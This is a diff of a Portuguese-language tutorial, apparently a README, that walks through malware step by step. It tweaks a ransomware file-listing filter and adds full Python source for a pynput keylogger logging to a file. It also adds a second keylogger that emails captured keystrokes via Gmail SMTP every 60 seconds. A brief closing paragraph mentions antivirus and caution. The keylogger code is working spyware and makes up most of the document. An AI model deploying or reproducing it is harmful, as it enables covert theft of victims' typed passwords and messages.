@@ -98,7 +98,7 @@ def encontrar_arquivos(diretorio):
     for raiz, _, arquivos in os.walk(diretorio):
         for nome in arquivos:
             caminho = os.path.join(raiz, nome)
-            if nome != "ransonware.py" and not nome.endswith(".key"):
+            if nome != "ransomware.py" and not nome.endswith(".key"):
                 lista.append(caminho)
     return lista
 ```
@@ -118,8 +118,132 @@ if __name__ == "__main__":
 ```
 Para finalizar garantimos que tudo será executado corretamente.
 
+## Keylogger
+Passo #1
 
+Para dar inicio a nosso keylogger importamos a dependência:
+```python
+from pynput import keyboard
+```
+Passo #2
+Com o objeto "ignorar" declaramos quais teclas não vão ser capturadas pelo nosso keylogger.
+```python
+ignorar = {
+    keyboard.Key.shift,
+    keyboard.Key.shift_r,
+    keyboard.Key.ctrl_l,
+    keyboard.Key.ctrl_r,
+    keyboard.Key.alt_l,
+    keyboard.Key.alt_r,
+    keyboard.Key.caps_lock,
+    keyboard.Key.cmd
+}
+```
+Passo #3
+```python
+def on_press(key):
+    try:
+        with open("log.txt","a", encoding="utf-8") as f:
+            f.write(key.char)
+    except AttributeError:
+        with open("log.txt", "a", encoding="utf-8") as f:
+            if key == keyboard.Key.space:
+                f.write(" ")
+            elif key == keyboard.Key.enter:
+                f.write("\n")
+            elif key == keyboard.Key.tab:
+                f.write("\t")
+            elif key == keyboard.Key.backspace:
+                f.write(" ")
+            elif key == keyboard.Key.esc:
+                f.write(" [ESC]")
+            elif key in ignorar:
+                pass
+            else:
+                f.write(f"[{key}]")
+```
+com esta função definimos que as teclas capturadas serão armazenadas em um arquivo chamado "log.txt", e também definimos como nosso keylogger irá se comportar com teclas específicas como:
+```python
+elif key == keyboard.Key.esc:
+                f.write(" [ESC]")
+```
+que irá escrever "[ESC]" em nosso txt.
+Passo #4
+Por fim definimos um listener para nosso keylogger com o código:
+```python
+with keyboard.Listener(on_press=on_press) as listener:
+    listener.join()
+```
 
+## Keylogger_email
+Passo #1
+Começamos importando as dependências:
+```python
+from pynput import keyboard
+import smtplib
+from email.mime.text import MIMEText
+from threading import Timer
+```
+Passo #2
+Definimos o email que vai enviar/receber os dados capturados pelo keylogger
+```python
+#Configurações de e-mail
+EMAIL_ORIGEM = "exemplo@gmail.com"
+EMAIL_DESTINO = "exemplo@gmail.com"
+SENHA_EMAIL = "xxxx xxxx xxxx xxxx"
+```
+Passo #3
+```python
+def enviar_email():
+    global log
+    if log:
+        msg = MIMEText(log)
+        msg['SUBJECT'] = "Dados capturados pelo keylogger"
+        msg['From'] = EMAIL_ORIGEM
+        msg['To'] = EMAIL_DESTINO
+        try:
+            server = smtplib.SMTP("smtp.gmail.com", 587)
+            server.starttls()
+            server.login(EMAIL_ORIGEM, SENHA_EMAIL)
+            server.send_message(msg)
+            server.quit()
+        except Exception as e:
+            print("Erro ao enviar", e)
 
+        log = ""
 
+    #Agendar envio a cada 60 segundos
+    Timer(60, enviar_email).start()
+```
+Nesta função escrevemos o código que realizará o envio dos dados capturados para o email definido anteriormente também adicionamos um timer para enviar os dados a cada 60 segundos.
+
+Passo #4
+```python
+def on_press(key):
+    global log
+    try:
+        log+= key.char
+    except AttributeError:
+        if key == keyboard.Key.space:
+            log += " "
+        elif key == keyboard.Key.enter:
+            log += "\n"
+        elif keyboard.Key.backspace:
+            log +="[<]"
+        else:
+            pass 
+```
+Nesta função configuramos o keylogger para saber quais teclas serão ignoradas e como ele irá reagir a teclas especificas.
+
+Passo #5
+```python
+
+with keyboard.Listener(on_press=on_press) as listener:
+    enviar_email()
+    listener.join()
+```
+Nesta última função adicionamos um listener para capturar as teclas e iniciamos o a função que enviará os dados capturados pelo email.
+
+## Como podemos nos proteger?
+Para nos protegermos devemos ter serviços de antivírus e firewalls confiáveis e bem configurados, durante os testes do ransomwre por exemplo o microsoft defender do Windows excluiu o arquivo antes de eu conseguir executá-lo. também devemos ter conciência de como interagimos na internet ou seja não abrir links e executáveis suspeitos ou confiar em emails de remetentes desconhecidos.
 
